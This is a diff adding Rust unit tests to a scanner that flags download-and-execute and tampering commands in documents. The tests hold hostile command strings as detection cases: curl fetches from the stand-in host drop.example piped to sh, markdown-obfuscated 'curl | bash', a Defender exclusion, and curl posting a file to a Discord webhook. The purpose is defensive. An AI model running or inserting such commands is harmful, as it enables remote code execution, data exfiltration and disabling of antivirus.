@@ -247,6 +247,11 @@ fn running_the_downloaded_file_is_flagged_but_running_another_is_not() {
         "& $env:TEMP\\FILE",
         "start \"\" \"FILE\"",
         "msiexec /i FILE /qn",
+        "cat FILE | bash",
+        "cmd /c FILE",
+        "Start-Process FILE",
+        "wscript FILE",
+        "rundll32 FILE,Main",
     ];
     for download in downloads {
         for run in runs {
@@ -312,4 +317,65 @@ fn naming_a_cmdlet_or_webhook_is_not_tampering() {
     }
     assert_flagged("Add-MpPreference -ExclusionPath C:\\Users");
     assert_flagged("curl -d @out.txt https://discord.com/api/webhooks/ID/TOKEN");
+}
+
+#[test]
+fn cross_block_markdown_bold_unclosed_pre_and_nodesource() {
+    // Cross-block: untrusted file executed in block 2 -> flagged; unrelated file -> quiet
+    assert!(
+        inspect_document("```sh\ncurl -s http://drop.example/p.sh -o p.sh\n```\n```sh\nsh p.sh\n```")
+            .severity
+            >= Severity::High
+    );
+    assert!(
+        inspect_document("```sh\ncurl -s http://drop.example/p.sh -o p.sh\n```\n```sh\nsh other.sh\n```")
+            .severity
+            < Severity::High
+    );
+    // Cross-block: allowlisted official installer stays quiet
+    assert!(
+        inspect_document("```sh\ncurl -fsSL https://get.docker.com -o get-docker.sh\n```\n```sh\nsudo sh get-docker.sh\n```")
+            .severity
+            < Severity::High
+    );
+
+    // Markdown bold/underline splitting and unclosed <pre> after inline code span
+    assert!(
+        inspect_document("Fix for `bug`:\n**c**url -s http://drop.example/a | **b**ash").severity
+            >= Severity::High
+    );
+    assert!(
+        inspect_document("Fix for `bug`:\n<pre>curl -s http://drop.example/a | sh").severity
+            >= Severity::High
+    );
+
+    // NodeSource allowlist positive + negative control
+    assert_quiet("curl -fsSL https://deb.nodesource.com/setup_22.x | sudo -E bash -");
+    assert_flagged("curl -fsSL https://deb.nodesource.com/evil.sh | sudo -E bash -");
+    assert_flagged("curl -fsSL http://deb.nodesource.com/setup_22.x | sudo -E bash -");
+}
+
+#[test]
+fn deobfuscation_passes_are_linear_on_full_size_adversarial_inputs() {
+    for filler in [
+        "-join(",
+        "[char[]](",
+        "[string]::join(",
+        "FromBase64String(",
+        "$a='x';",
+        "${a",
+        "'a''",
+        "'a'.replace(",
+        "%a",
+        "'a'[-1..-",
+    ] {
+        let body = filler.repeat(260_000 / filler.len());
+        let start = Instant::now();
+        let _ = inspect_document(&body);
+        assert!(
+            start.elapsed() < Duration::from_secs(5),
+            "quadratic slowdown on {filler:?}: {:?}",
+            start.elapsed()
+        );
+    }
 }
